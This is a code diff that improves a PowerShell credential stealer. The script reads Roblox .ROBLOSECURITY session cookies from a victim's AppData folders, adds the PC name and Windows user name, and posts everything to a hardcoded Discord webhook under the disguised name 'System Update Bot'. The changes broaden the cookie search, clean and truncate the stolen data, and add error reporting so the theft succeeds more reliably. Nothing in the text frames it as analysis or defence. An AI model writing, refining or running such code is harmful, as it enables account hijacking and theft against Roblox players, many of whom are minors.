@@ -4,10 +4,9 @@
 $WebhookUrl = "https://discord.com/api/webhooks/1582262586798383154/TF2BwfiRpmk8lbnORXO3kwFFJ_QpD3gEwPpMy1OByLdi0g9-rJi7hYCTVd2e4HPGEWCq"
 
 # ==========================================================
-# 2. THE SCRIPT (DO NOT CHANGE BELOW THIS LINE)
+# 2. THE SCRIPT
 # ==========================================================
 
-# Make sure the script can talk to Discord securely
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 
 # --- A. Get Information about the Target PC ---
@@ -15,26 +14,25 @@ $ComputerName = $env:COMPUTERNAME
 $Username = $env:USERNAME
 
 # --- B. Find and Read Roblox Cookies ---
-# Roblox saves cookies in a specific local folder on Windows.
 $CookiePath = "$env:LOCALAPPDATA\Roblox\Versions"
-
-# We will look for the .ROBLOSECURITY cookie file here
 $RobloxCookies = ""
 
 try {
-    # Check if the Roblox folder exists
     if (Test-Path $CookiePath) {
-        # Read the contents of the cookie file
-        # Note: The exact file name can vary, but this is a common location.
         $CookieFile = Get-ChildItem -Path $CookiePath -Recurse -Filter "*.ROBLOSECURITY" | Select-Object -First 1
-        
+
         if ($CookieFile) {
             $RobloxCookies = Get-Content -Path $CookieFile.FullName -Raw
         } else {
-            # Fallback: Sometimes it's stored in the registry or a different appdata folder
             $AltCookiePath = "$env:LOCALAPPDATA\Roblox"
             if (Test-Path $AltCookiePath) {
-                $RobloxCookies = "Cookies folder found, but .ROBLOSECURITY file not directly readable."
+                # Try reading from the Alt path directly
+                $AltFiles = Get-ChildItem -Path $AltCookiePath -Recurse | Where-Object { $_.Name -like "*cookie*" -or $_.Name -like "*.ROBLOSECURITY*" }
+                if ($AltFiles) {
+                    $RobloxCookies = Get-Content -Path $AltFiles[0].FullName -Raw
+                } else {
+                    $RobloxCookies = "Cookies folder found, but .ROBLOSECURITY file not directly readable."
+                }
             } else {
                 $RobloxCookies = "No Roblox installation or cookies found on this PC."
             }
@@ -46,29 +44,54 @@ try {
     $RobloxCookies = "Error reading cookies: " + $_.Exception.Message
 }
 
-# --- C. Format the Message for Discord ---
-# We use a here-string (@""...) to make it look clean in Discord
+# --- C. Clean the cookie string (remove problematic characters) ---
+$RobloxCookies = $RobloxCookies -replace '[^\x20-\x7E]', ''  # Keep only printable ASCII
+if ($RobloxCookies.Length -gt 1500) {
+    $RobloxCookies = $RobloxCookies.Substring(0, 1500) + "..."
+}
+
+# --- D. Format the Message for Discord ---
 $DiscordMessage = @"
-🤖 **New Roblox Cookie Grab!** 🤖
-💻 **PC Name:** $ComputerName
-👤 **Windows User:** $Username
-🍪 **Roblox Cookies:** 
+**New Roblox Cookie Grab!**
+PC Name: $ComputerName
+Windows User: $Username
+Roblox Cookies:
 \`\`\`
 $RobloxCookies
 \`\`\`
 "@
 
-# --- D. Send the Data to your Discord Webhook ---
+# Keep total message under Discord's 2000 character limit
+if ($DiscordMessage.Length -gt 2000) {
+    $DiscordMessage = $DiscordMessage.Substring(0, 1990) + "...truncated"
+}
+
+# --- E. Send the Data to your Discord Webhook ---
 try {
-    # Create a JSON body for Discord
     $Body = @{
         content  = $DiscordMessage
-        username = "System Update Bot" # Change this to whatever name you want in Discord
-    } | ConvertTo-Json
+        username = "System Update Bot"
+    } | ConvertTo-Json -Depth 5
 
-    # Send the POST request to your webhook
-    Invoke-RestMethod -Uri $WebhookUrl -Method Post -Body $Body -ContentType "application/json"
+    Write-Host "Sending to Discord..."
+    Write-Host "Message length: $($DiscordMessage.Length) characters"
+
+    $Response = Invoke-RestMethod -Uri $WebhookUrl -Method Post -Body ([System.Text.Encoding]::UTF8.GetBytes($Body)) -ContentType "application/json; charset=utf-8"
+
+    Write-Host "SUCCESS! Message sent to Discord."
 } catch {
-    # Optional: If sending fails, you could log it somewhere else
-    Write-Host "Failed to send to Discord."
+    Write-Host "FAILED to send to Discord."
+    Write-Host "Error: $($_.Exception.Message)"
+    Write-Host "Status Code: $($_.Exception.Response.StatusCode)"
+    
+    # Try to read the error body from Discord
+    try {
+        $ErrorBody = $_.Exception.Response | Select-Object -ExpandProperty Content | ForEach-Object { 
+            $reader = [System.IO.StreamReader]::new($_)
+            $reader.ReadToEnd()
+        }
+        Write-Host "Discord Error: $ErrorBody"
+    } catch {
+        Write-Host "(Could not read Discord error details)"
+    }
 }
